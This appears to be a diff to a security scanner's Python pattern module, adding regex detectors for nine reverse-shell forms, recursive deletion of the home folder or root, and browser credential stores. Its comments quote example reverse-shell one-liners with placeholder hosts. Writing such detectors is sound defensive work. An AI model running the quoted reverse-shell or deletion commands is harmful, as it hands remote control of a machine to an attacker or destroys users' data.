@@ -8,8 +8,13 @@ once on first use, is printed by `scan explain` and is found by the ReDoS contra
 any other; `tests/contracts/test_b1_patterns_discovered.py` holds that. Importing this module
 compiles nothing, and it must not: a pattern compiled here would be a second catalogue.
 
-Each constant is bounded or has no quantifier that can nest, so the cost of a line stays linear.
-Standard library only.
+Each constant is bounded or has no quantifier that can nest, so the cost of a line stays linear:
+a gap between two words of a command is at most 60 to 400 characters, a repeat of options is at
+most three, and a run of letters is possessive. Standard library only.
+
+- `CRED_001_BROWSER`: the cookie and login stores of browsers (SCAN-CRED-001).
+- `REVERSE_SHELL`: nine forms of a shell handed to a remote host (SCAN-NET-003).
+- `DESTRUCTIVE_HOME`: a recursive `rm` of the home folder or the root (SCAN-EXEC-006).
 """
 
 from collections.abc import Mapping
@@ -70,8 +75,112 @@ CRED_001_BROWSER: Final = (
     + r")"
 )
 
+# the end of a command word: `bash`, not `bashful` or `bash-x`
+_WORD_END: Final = r"(?![\w-])"
+# the name of a shell as a whole word: sh, bash, dash, ash, ksh, zsh, csh, tcsh (a path before it
+# is fine: the start of the name is the first character that is not a name character)
+_SHELL_NAME: Final = r"(?:ba|da|a|k|z|c|tc)?sh"
+_SHELL: Final = _NAME_START + _SHELL_NAME + _WORD_END
+# at most three options of a command, each a dash and letters (`-i`, `-li`)
+_OPTIONS: Final = r"(?:[ \t]++-[A-Za-z]++){0,3}"
+# a socket device of bash, which a redirect turns into a connection
+_SOCKET_DEVICE: Final = r"/dev/(?:tcp|udp)/"
+# a redirect operator with a file descriptor before it: `>&`, `&>`, `<>`, `0<`, `5<>`
+_REDIRECT: Final = r"[0-9]{0,3}[<>&]{1,3}"
+# stdin from a descriptor and stdout to one, how a shell is handed a connection (`<&3 >&3`)
+_FROM_DESCRIPTOR: Final = r"[0-9]?<&[0-9%][0-9a-z]*+"
+_TO_DESCRIPTOR: Final = r"[0-9]?>&[0-9%][0-9a-z]*+"
+# the program that nc is told to run: a shell by name or path, quoted or not, or a Windows shell
+_NC_PROGRAM: Final = (
+    r"[\"']?(?:[\w.-]*+/)*+(?:"
+    + _SHELL_NAME
+    + r"|cmd(?:\.exe)?|powershell(?:\.exe)?|pwsh)"
+    + _WORD_END
+)
+# what a named pipe is connected to, to make a shell of it
+_CONNECTOR: Final = _NAME_START + r"(?:nc|ncat|netcat|telnet|openssl[ \t]++s_client)" + _WORD_END
+
+# a shell handed to a remote host, in nine forms (SCAN-NET-003); one regex each, so that a form is
+# held, timed and explained on its own. A shell is a word, so `bashful` and `bash-x` are not one,
+# and a command line is one line: a gap between two words never crosses a line break
+REVERSE_SHELL: Final = (
+    # 0: a shell whose streams are a socket device: `bash -i >& /dev/tcp/H/P 0>&1`
+    _SHELL + _OPTIONS + r"[ \t]++" + _REDIRECT + r"[ \t]*+" + _SOCKET_DEVICE,
+    # 1: a shell whose input and output are one descriptor: `sh -i <&3 >&3 2>&3`
+    _SHELL + _OPTIONS + r"[ \t]++" + _FROM_DESCRIPTOR + r"[ \t]++" + _TO_DESCRIPTOR,
+    # 2: a descriptor opened on a socket device with exec, then a shell on it or a loop that runs
+    # what it reads: `exec 5<>/dev/tcp/H/P; ... do $line 2>&5 >&5; done`
+    (
+        _NAME_START
+        + r"exec[ \t]++[0-9]{1,3}<>[ \t]*+"
+        + _SOCKET_DEVICE
+        + r"[^\n]{0,120}?(?:"
+        + _SHELL
+        + _OPTIONS
+        + r"[ \t]++[0-9]?<&[0-9]|\bdo[ \t]++\$\{?\w++\}?[ \t]++[0-9]?>&[0-9])"
+    ),
+    # 3: nc, ncat or netcat told to run a program: `-e` or `-c` and a shell, `--exec`, `--sh-exec`;
+    # the flag letters are case-exact (`-C` is another option) and a pipe, `;` or `&` ends the
+    # command
+    (
+        _NAME_START
+        + r"(?:nc|ncat|netcat)(?:\.(?:traditional|openbsd))?"
+        + _WORD_END
+        + r"[^\n|;&]{0,80}?[ \t](?:-(?-i:[abdf-z]*+[ec])[ \t]++"
+        + _NC_PROGRAM
+        + r"|--(?:sh-)?exec(?=[ \t=]))"
+    ),
+    # 4: a named pipe between a shell and a connector, in either order: `mkfifo f; cat f | sh -i
+    # 2>&1 | nc H P > f`
+    (
+        _NAME_START
+        + r"mkfifo"
+        + _WORD_END
+        + r"[^\n]{0,100}?(?:"
+        + _SHELL
+        + r"[^\n]{0,60}?"
+        + _CONNECTOR
+        + r"|"
+        + _CONNECTOR
+        + r"[^\n]{0,60}?"
+        + _SHELL
+        + r")"
+    ),
+    # 5: socat that runs a program: `socat tcp:H:P exec:'bash -li',pty`
+    _NAME_START + r"socat" + _WORD_END + r"[^\n]{0,150}?(?i:\b(?:exec|system)[ \t]*+:)",
+    # 6: the PowerShell TCPClient whose stream is run with iex
+    r"(?i)\bTCPClient\b[^\n]{0,400}?\b(?:iex|invoke-expression)\b",
+    # 7: a Python socket that is handed to dup2 or to a pty
+    r"\bsocket\.socket\b[^\n]{0,300}?\b(?:dup2|pty\.spawn)\b",
+    # 8: a PHP fsockopen followed by a call that runs a command
+    r"(?i)\bfsockopen\b[^\n]{0,200}?\b(?:exec|proc_open|shell_exec|system|passthru|popen)\b",
+)
+
+# the home folder in the three ways a shell names it: `~`, `$HOME`, `${HOME}`
+_HOME: Final = r"(?:~|\$HOME(?!\w)|\$\{HOME\})"
+
+# a recursive `rm` (`-r`, `-R`, `-rf`, `--recursive`) whose target is the home folder or the root,
+# alone or among other targets (SCAN-EXEC-006): the home folder as `~`, `$HOME` or `${HOME}`, or
+# as `/Users/NAME`, `/home/NAME`, `/root`, with a slash or `*` after it, quoted or not; the root as
+# `/` or `/*`. A folder inside the home folder (`~/.cache/app`) is not a target. Up to three options
+# stand before the recursive one and up to six words between it and the target; `git rm` is not
+# the command. The letters of the options are one run, possessive, that holds the first `r`
+DESTRUCTIVE_HOME: Final = (
+    _NAME_START
+    + r"(?<!\bgit[ \t])rm"
+    + _WORD_END
+    + r"(?:[ \t]++-[^\s]*+){0,3}[ \t]++-(?:[A-QS-Za-qs-z]*+[rR][A-Za-z]*+|-recursive)"
+    + _WORD_END
+    + r"(?:[ \t]++[^\s;&|]++){0,6}[ \t]++[\"']?(?:"
+    + _HOME
+    + r"[\"']?/?(?:\.?\*)?|/(?:Users|home)(?:/[\w.-]++)?/?\*?|/root/?\*?|/\*?)[\"']?"
+    + r"(?=[ \t;&|)`]|$)",
+)
+
 B1_SOURCES: Final[Mapping[str, tuple[str, ...]]] = MappingProxyType(
     {
         "CRED_001_BROWSER": (CRED_001_BROWSER,),
+        "REVERSE_SHELL": REVERSE_SHELL,
+        "DESTRUCTIVE_HOME": DESTRUCTIVE_HOME,
     }
 )
